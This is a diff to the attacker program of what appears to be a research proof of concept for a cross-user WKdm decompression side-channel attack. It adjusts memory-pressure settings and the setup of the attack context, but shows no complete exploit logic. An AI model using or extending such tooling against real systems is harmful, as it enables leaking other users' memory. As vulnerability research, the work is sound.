@@ -1,4 +1,4 @@
-/* attacker.c — Cross-UID WKdm decompression-oracle attacker.
+/* attacker.c - Cross-UID WKdm decompression-oracle attacker.
  *
  * Mirrors the orchestration shape of compression-side attacker.c. The victim
  * page address is passed on the command line (printed as VICTIM_PAGE=0x... by
@@ -19,7 +19,8 @@ int main(int argc, char** argv) {
   int pressure_margin_mb  = ENV_INT("WKDM_PRESSURE_MARGIN_MB", ATTACK_PRESSURE_MARGIN_MB);
   int pressure_window_pct = ENV_INT("WKDM_CHURN_WINDOW_PCT",   ATTACK_CHURN_WINDOW_PCT);
   int pressure_workers    = ENV_INT("WKDM_CHURN_WORKERS",      ATTACK_CHURN_WORKERS);
-  int stage1_only         = ENV_INT("WKDM_STAGE1_ONLY",        0);
+  int cold_alloc_mb       = ENV_INT("WKDM_COLD_ALLOC_MB",      ATTACK_COLD_ALLOC_MB);
+  int stage1_only        = ENV_INT("WKDM_STAGE1_ONLY",        0);
   int comp_detect_ms      = ENV_INT("WKDM_COMP_DETECT_MS",     ATTACK_COMP_DETECT_MS_DEFAULT);
   uint64_t comp_wait_ns   = (uint64_t)comp_detect_ms * 1000000ULL;
 
@@ -70,22 +71,20 @@ int main(int argc, char** argv) {
   LOG_INFO("Connected.\n");
 
   attack_ctx_t ctx = {
-    .sock_fd     = sock_fd,
-    .victim_pid  = 0,
-    .victim_addr = victim_addr,
+    .sock_fd = sock_fd,
   };
 
   LOG_PHASE("Setting up memory pressure...\n");
   pin_perf_core(ATTACK_ATTACKER_CORE_TAG);
 
-  LOG_INFO("Pressure setup: margin=%dMB window=%d%% workers=%d churn-core-tags=%d..%d\n",
-           pressure_margin_mb, pressure_window_pct, pressure_workers,
+  LOG_INFO("Pressure setup: margin=%dMB window=%d%% workers=%d cold=%dMB churn-core-tags=%d..%d\n",
+           pressure_margin_mb, pressure_window_pct, pressure_workers, cold_alloc_mb,
            ATTACK_CHURN_CORE_TAG_BASE, ATTACK_CHURN_CORE_TAG_BASE + pressure_workers - 1);
 
   uint64_t pressure_start = now_ns();
   uint64_t phys = get_phys_mem();
-  if (setup_pressure(&pressure, phys, pressure_margin_mb, pressure_window_pct,
-                     pressure_workers, ATTACK_CHURN_CORE_TAG_BASE, /*use_unique_fill=*/1) < 0) {
+  if (setup_pressure_decompression(&pressure, phys, pressure_margin_mb, pressure_window_pct,
+                                   pressure_workers, ATTACK_CHURN_CORE_TAG_BASE, cold_alloc_mb) < 0) {
     LOG_ERROR("FATAL: pressure setup failed\n");
     return 1;
   }
